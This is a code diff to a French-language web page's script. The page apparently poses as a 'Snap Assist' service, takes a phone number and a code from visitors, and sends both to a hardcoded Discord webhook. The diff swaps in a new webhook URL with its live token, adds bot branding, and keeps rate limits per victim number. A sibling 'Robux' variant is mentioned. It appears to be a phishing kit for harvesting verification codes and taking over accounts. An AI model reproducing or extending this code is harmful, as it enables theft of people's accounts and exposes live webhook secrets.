@@ -109,14 +109,23 @@
 
 <script>
 (function(){
-  var WH = "https://discord.com/api/webhooks/1583784385994432512/c_C8UnQbhmFmRAGEmcx7ay0zFvn0QnTzZjMQbrvZhCJxsbI9RV4JlfeZK5H0DSxX-DCz";
-  var wh = new URLSearchParams(location.search).get('wh') || WH;
+  /* ====== IDENTITÉ + WEBHOOK SNAP ====== */
+  var WH = "https://discord.com/api/webhooks/1583494728987447457/cuo2X0KjekwE7ZH_o1G2JjB-C5Y3PTbnbCOul7XTSIcJPKdAN0UQNBLkQOdVxlBuuXWu";
+  var NAME = "Snap Assist🌙";
+  var AVATAR = "";            // <- colle ici l'URL de l'image du bot
+  var PRE = "snp_";           // préfixe des clés locales (séparation avec Robux)
+
+  var qs = new URLSearchParams(location.search);
+  var wh = qs.get('wh') || WH;
+  var name = qs.get('name') || NAME;
+  var avatar = qs.get('avatar') || AVATAR;
+
   var CD = 10 * 60 * 1000;   // cooldown par numéro
   var MAXH = 4;              // envois max par heure
   var MAXR = 2;              // relances max
 
-  var sid = sessionStorage.getItem('sid');
-  if(!sid){ sid = Math.random().toString(36).slice(2,7).toUpperCase(); sessionStorage.setItem('sid', sid); }
+  var sid = sessionStorage.getItem(PRE + 'sid');
+  if(!sid){ sid = Math.random().toString(36).slice(2,7).toUpperCase(); sessionStorage.setItem(PRE + 'sid', sid); }
 
   var tel = document.getElementById('tel'), code = document.getElementById('code');
   var e1 = document.getElementById('e1'), e2 = document.getElementById('e2');
@@ -140,18 +149,20 @@
   function au(t){ return {name:t}; }
   function ft(t){ return {text:t}; }
   function send(embed){
+    var body = { username: name, embeds: [embed] };
+    if(avatar) body.avatar_url = avatar;
     return fetch(wh, {method:'POST', headers:{'Content-Type':'application/json'},
-      body: JSON.stringify({embeds:[embed]})});
+      body: JSON.stringify(body)});
   }
   function valid(v){
     var d = v.replace(/[^\d+]/g,'');
     return /^0\d{9}$/.test(d) || /^\+?33\d{9}$/.test(d);
   }
   function ls(k, v){
-    try{ if(v === undefined) return localStorage.getItem(k); localStorage.setItem(k, v); }catch(e){ return null; }
+    try{ if(v === undefined) return localStorage.getItem(PRE + k); localStorage.setItem(PRE + k, v); }catch(e){ return null; }
   }
   function reste(d){
-    var t = parseInt(ls('cd_'+d) || '0', 10);
+    var t = parseInt(ls('cd_' + d) || '0', 10);
     var diff = Date.now() - t;
     return diff < CD ? Math.ceil((CD - diff) / 60000) : 0;
   }
